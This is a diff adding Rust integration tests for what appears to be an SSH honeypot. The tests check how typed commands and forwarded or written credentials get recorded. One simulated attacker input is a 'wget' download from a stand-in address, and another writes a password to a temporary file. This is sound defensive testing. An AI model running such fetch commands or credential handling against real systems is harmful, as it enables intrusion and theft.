@@ -1340,3 +1340,196 @@ async fn input_that_is_not_kept_whole_is_flagged() {
         farm.stop().await;
     }
 }
+
+/// The command events of a run, as `(command line, run)` in the order published.
+fn commands_of(events: &[serde_json::Value]) -> Vec<(String, bool)> {
+    of_dataset(events, "rshoney.command")
+        .iter()
+        .filter_map(|e| {
+            let line = str_at(e, "/process/command_line")?.to_owned();
+            let run = e.pointer("/rshoney/command/executed") != Some(&false.into());
+            Some((line, run))
+        })
+        .collect()
+}
+
+/// What a client typed behind a slow command and then left is on record: with a terminal the
+/// command line is hung up, so the lines are recorded as received and not run; without one
+/// it goes on and runs them.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn openssh_commands_typed_behind_a_slow_one_are_recorded_when_the_client_leaves() {
+    let Some(ssh) = OpenSsh::find() else {
+        eprintln!("SKIPPED: no OpenSSH client on PATH");
+        return;
+    };
+    let mut farm = Farm::start(FarmOpts {
+        configure: Some(Box::new(|c: &mut NodeConfig, _| shell_catalog(c))),
+        decoys_from: Some(Box::new(|f: &Fleet| vec![shell_decoy(f)])),
+        ..FarmOpts::default()
+    })
+    .await;
+    let port = farm.addr(DECOY_IP, SSH_PORT).port();
+    for (extra, marker) in [("-tt", "with-terminal"), ("-T", "no-terminal")] {
+        let mut c = ssh.command(port, USER, PASSWORD, false, &[extra]);
+        c.stdin(std::process::Stdio::piped());
+        let mut child = c.spawn().unwrap_or_else(|e| panic!("{e}"));
+        let mut stdin = child.stdin.take().unwrap_or_else(|| panic!("no stdin"));
+        let end = if extra == "-tt" { "\r" } else { "\n" };
+        let typed = format!(
+            "echo started-{marker}{end}sleep 30{end}echo typed-{marker}{end}\
+             wget http://203.0.113.9/{marker}{end}"
+        );
+        stdin
+            .write_all(typed.as_bytes())
+            .await
+            .unwrap_or_else(|e| panic!("{e}"));
+        stdin.flush().await.unwrap_or_else(|e| panic!("{e}"));
+        // The client has had time to authenticate, to send it and to be running `sleep`.
+        let mut seen = Vec::new();
+        let mut stdout = child.stdout.take().unwrap_or_else(|| panic!("no stdout"));
+        let wanted = format!("started-{marker}");
+        let deadline = tokio::time::Instant::now() + Duration::from_secs(30);
+        let mut buf = [0u8; 256];
+        while String::from_utf8_lossy(&seen)
+            .matches(wanted.as_str())
+            .count()
+            < if extra == "-tt" { 2 } else { 1 }
+        {
+            let n = tokio::time::timeout_at(deadline, stdout.read(&mut buf))
+                .await
+                .unwrap_or_else(|_| panic!("no answer: {:?}", String::from_utf8_lossy(&seen)))
+                .unwrap_or_else(|e| panic!("{e}"));
+            assert!(n > 0, "closed: {:?}", String::from_utf8_lossy(&seen));
+            seen.extend_from_slice(&buf[..n]);
+        }
+        tokio::time::sleep(Duration::from_millis(500)).await;
+        child.kill().await.unwrap_or_else(|e| panic!("{e}"));
+        drop(stdin);
+    }
+    let events = farm.wait_summaries(2).await;
+    assert_events_valid(&events);
+    farm.stop().await;
+    let commands = commands_of(&events);
+    let ran = |line: &str| {
+        commands
+            .iter()
+            .filter(|(l, _)| l == line)
+            .map(|(_, run)| *run)
+            .collect::<Vec<_>>()
+    };
+    // The slow command was read and run in both; the lines behind it, once each.
+    for marker in ["with-terminal", "no-terminal"] {
+        assert_eq!(
+            ran(&format!("echo started-{marker}")),
+            [true],
+            "{commands:?}"
+        );
+        let behind = [
+            format!("echo typed-{marker}"),
+            format!("wget http://203.0.113.9/{marker}"),
+        ];
+        for line in behind {
+            assert_eq!(
+                ran(&line),
+                [marker == "no-terminal"],
+                "{line}: {commands:?}"
+            );
+        }
+    }
+    assert_eq!(
+        commands.iter().filter(|(l, _)| l == "sleep 30").count(),
+        2,
+        "{commands:?}"
+    );
+}
+
+/// What goes over a forwarded channel, and what a shell writes to a file, is marked when it
+/// holds a password of the persona.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn openssh_forwarded_and_written_bytes_that_hold_a_password_are_marked() {
+    let Some(ssh) = OpenSsh::find() else {
+        eprintln!("SKIPPED: no OpenSSH client on PATH");
+        return;
+    };
+    let mut farm = Farm::start(FarmOpts {
+        configure: Some(Box::new(|c: &mut NodeConfig, dir: &std::path::Path| {
+            shell_catalog(c);
+            let text = std::fs::read_to_string(fixtures().join("illustrative-ssh.yaml"))
+                .unwrap_or_else(|e| panic!("{e}"));
+            let copy = dir.join("ssh-discard.yaml");
+            std::fs::write(
+                &copy,
+                format!("{text}\nforwarding:\n  direct_tcpip:\n    otherwise: discard\n"),
+            )
+            .unwrap_or_else(|e| panic!("{e}"));
+            c.catalog
+                .descriptors
+                .entry("ssh".into())
+                .or_default()
+                .insert(PROFILE_NAME.into(), copy);
+        })),
+        decoys_from: Some(Box::new(|f: &Fleet| vec![shell_decoy(f)])),
+        ..FarmOpts::default()
+    })
+    .await;
+    let port = farm.addr(DECOY_IP, SSH_PORT).port();
+
+    let secret = format!("AUTH LOGIN {PASSWORD}\r\n");
+    let plain = "EHLO relay.example.net\r\n".to_owned();
+    for payload in [&secret, &plain] {
+        let mut child = ssh
+            .command(port, USER, PASSWORD, false, &["-W", "mail.example.net:25"])
+            .stdin(std::process::Stdio::piped())
+            .spawn()
+            .unwrap_or_else(|e| panic!("ssh: {e}"));
+        let mut stdin = child.stdin.take().unwrap_or_else(|| panic!("stdin"));
+        stdin
+            .write_all(payload.as_bytes())
+            .await
+            .unwrap_or_else(|e| panic!("{e}"));
+        stdin.flush().await.unwrap_or_else(|e| panic!("{e}"));
+        tokio::time::sleep(Duration::from_millis(1500)).await;
+        drop(stdin);
+        // The decoy never answers a discarded channel: end the client.
+        let _ = tokio::time::timeout(Duration::from_secs(10), child.wait()).await;
+        let _ = child.kill().await;
+    }
+    let written = format!("printf '%s\\n' {PASSWORD} > /tmp/pw");
+    let r = ssh.exec(port, USER, PASSWORD, false, &written).await;
+    assert_eq!(r.status, Some(0), "{r:?}");
+
+    let events = farm.wait_summaries(3).await;
+    assert_events_valid(&events);
+    let labels = artifact_labels(&farm, &events);
+    let marked_of = |bytes: &[u8]| -> Vec<bool> {
+        let digest = sha_hex(bytes);
+        labels
+            .iter()
+            .filter(|(sha, _)| *sha == digest)
+            .map(|(_, l)| l.ends_with(";access=credential"))
+            .collect()
+    };
+    assert_eq!(marked_of(secret.as_bytes()), [true], "{labels:?}");
+    assert_eq!(marked_of(plain.as_bytes()), [false], "{labels:?}");
+    let file = format!("{PASSWORD}\n");
+    let of_file = marked_of(file.as_bytes());
+    assert!(!of_file.is_empty(), "{labels:?}");
+    assert!(of_file.iter().all(|m| *m), "{labels:?}");
+    for bytes in [secret.as_bytes(), file.as_bytes()] {
+        let digest = sha_hex(bytes);
+        let named: Vec<&serde_json::Value> = events
+            .iter()
+            .filter(|e| e.to_string().contains(&digest))
+            .collect();
+        assert!(!named.is_empty(), "no event names the object");
+        assert!(
+            named
+                .iter()
+                .any(|e| str_at(e, "/rshoney/ssh/access") == Some("credential")
+                    || e.pointer("/rshoney/artifact/access").is_some()),
+            "{}",
+            dump(&named)
+        );
+    }
+    farm.stop().await;
+}
